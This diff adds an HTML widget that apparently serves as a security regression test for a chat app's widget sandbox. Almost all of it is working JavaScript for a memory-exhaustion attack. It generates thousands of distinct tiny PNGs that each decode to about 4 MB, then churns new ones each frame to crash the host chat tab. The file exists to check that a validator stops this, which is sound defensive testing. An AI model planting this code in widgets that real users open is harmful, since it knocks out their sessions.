@@ -1,0 +1,78 @@
+<!-- Unbounded aggregate decoded-image memory (no total-image budget).
+     checkUrl() caps each data: image at 1 megapixel (url-policy.ts) but nothing sums decoded image
+     memory across the document (validator.ts has MAX_CANVAS_PIXELS for canvases, no image equivalent).
+     This widget generates a stream of DISTINCT, valid 1024x1024 1-bit PNGs (~0.9 KB each, under the 8 KB
+     attribute cap) that every decoder expands to 1024x1024x4 = 4 MB of RGBA. Phase 1 fills the visible
+     bubble with ~1800 of them (1x1 px, so all are painted -> all decoded -> ~7 GB resident). Phase 2
+     churns a few on-screen images with fresh distinct URLs each frame, so cumulative decode memory is
+     unbounded even though attached-node count never exceeds the 2000-node cap. On the web the widget
+     renders through a shadow root in the host chat page (no per-widget iframe): a renderer OOM takes
+     down the whole chat tab. Expected on a healthy build: the widget is stopped before any of this is
+     possible. data-stress on #status = estimated MB held.
+     tweb: the validator counts a widget's data: images together (2048² pixels, each URL once) and new ones on a rate
+     (1024² a second once loaded): phase 1 stops at its first batch (UPSTREAM.md item 15). -->
+<div class="widget">
+  <p id="status" data-stress="0">starting</p>
+  <div id="grid" style="line-height:0;font-size:0"></div>
+</div>
+<style>#grid img{width:1px;height:1px;}</style>
+<script>
+// ---- pure-JS megapixel-PNG generator (no zlib, no btoa dependency) ----
+function crc32(b){let c=~0;for(let i=0;i<b.length;i++){c^=b[i];for(let k=0;k<8;k++)c=(c>>>1)^(0xEDB88320&-(c&1));}return(~c)>>>0;}
+function adler32(len){var a=1,b=0,i;for(i=0;i<len;i++){b=(b+a)%65521;}return((b<<16)|a)>>>0;} // all-zero input
+var LBASE=[3,4,5,6,7,8,9,10,11,13,15,17,19,23,27,31,35,43,51,59,67,83,99,115,131,163,195,227,258];
+var LEXT=[0,0,0,0,0,0,0,0,1,1,1,1,2,2,2,2,3,3,3,3,4,4,4,4,5,5,5,5,0];
+var LSYM=[257,258,259,260,261,262,263,264,265,266,267,268,269,270,271,272,273,274,275,276,277,278,279,280,281,282,283,284,285];
+function W(){var out=[],cur=0,n=0;
+  function put(bit){cur|=bit<<n;if(++n===8){out.push(cur);cur=0;n=0;}}
+  function lsb(v,c){for(var i=0;i<c;i++)put((v>>i)&1);}
+  function code(v,c){for(var i=c-1;i>=0;i--)put((v>>i)&1);}
+  return{lsb:lsb,code:code,
+    lit:function(x){x<=143?code(0x30+x,8):code(0x190+(x-144),9);},
+    end:function(){code(0,7);},
+    match:function(len){var i=0;while(i<LBASE.length-1&&LBASE[i+1]<=len)i++;var s=LSYM[i];s<=279?code(s-256,7):code(192+(s-280),8);if(LEXT[i])lsb(len-LBASE[i],LEXT[i]);code(0,5);},
+    done:function(){if(n>0)out.push(cur);return out;}};
+}
+function deflateZeros(L){var w=W();w.lsb(1,1);w.lsb(1,2);w.lit(0);var rem=L-1;while(rem>=3){var t=rem>=258?258:rem;w.match(t);rem-=t;}while(rem-->0)w.lit(0);w.end();var body=w.done();var ad=adler32(L);return[0x78,0x01].concat(body,[(ad>>>24)&255,(ad>>>16)&255,(ad>>>8)&255,ad&255]);}
+function be32(x){return[(x>>>24)&255,(x>>>16)&255,(x>>>8)&255,x&255];}
+function chunk(type,data){var t=[type.charCodeAt(0),type.charCodeAt(1),type.charCodeAt(2),type.charCodeAt(3)];var crc=crc32(t.concat(data));return be32(data.length).concat(t,data,be32(crc));}
+var B64='ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz0123456789+/';
+function b64(a){var s='',i;for(i=0;i<a.length;i+=3){var x=a[i],y=i+1<a.length?a[i+1]:0,z=i+2<a.length?a[i+2]:0;s+=B64[x>>2]+B64[((x&3)<<4)|(y>>4)]+(i+1<a.length?B64[((y&15)<<2)|(z>>6)]:'=')+(i+2<a.length?B64[z&63]:'=');}return s;}
+var PREFIX_B64,IEND_BYTES;
+(function(){
+  var W0=1024,H0=1024,rowBytes=((W0+7)>>3)+1;
+  var ihdr=be32(W0).concat(be32(H0),[1,0,0,0,0]);
+  var prefix=[137,80,78,71,13,10,26,10].concat(chunk('IHDR',ihdr),chunk('IDAT',deflateZeros(rowBytes*H0)));
+  while(prefix.length%3)prefix=prefix.concat(chunk('tEXt',[105,0])); // 3-byte align so the tail base64s independently
+  PREFIX_B64='data:image/png;base64,'+b64(prefix);
+  IEND_BYTES=chunk('IEND',[]);
+})();
+function makeImage(tag){
+  var txt=[105,0];for(var i=0;i<tag.length;i++)txt.push(tag.charCodeAt(i));
+  return PREFIX_B64+b64(chunk('tEXt',txt).concat(IEND_BYTES));
+}
+// ---- the attack ----
+var root=document.getElementById('grid');
+var status=document.getElementById('status');
+var made=0,PER_MB=4; // each decoded image is ~4MB RGBA
+// Phase 1: fill the visible bubble with distinct full-resolution images (1x1 px each) so the
+// compositor must decode and retain every one. We stop short of the 2000-node cap.
+function report(note){status.textContent=made+' images decoded  ~'+(made*PER_MB)+' MB held'+(note?'  '+note:'');status.setAttribute('data-stress',String(made*PER_MB));}
+function build(){
+  var batch=0;
+  while(made<1800&&batch<60){var img=document.createElement('img');img.src=makeImage('b'+made);root.appendChild(img);made++;batch++;}
+  report();
+  if(made<1800)setTimeout(build,16);
+  else churn();
+}
+// Phase 2: the node cap bounds attached nodes, NOT cumulative decode memory. Reuse a handful of
+// visible <img> and reassign a fresh distinct megapixel URL each frame: unbounded decode pressure.
+var pool=[],seq=0;
+function churn(){
+  if(!pool.length){for(var i=0;i<8;i++){var p=root.children[i];p.style.width='40px';p.style.height='40px';pool.push(p);}}
+  for(var j=0;j<pool.length;j++){pool[j].src=makeImage('c'+(seq++));}
+  made+=pool.length;report('(churning)');
+  requestAnimationFrame(churn);
+}
+build();
+</script>
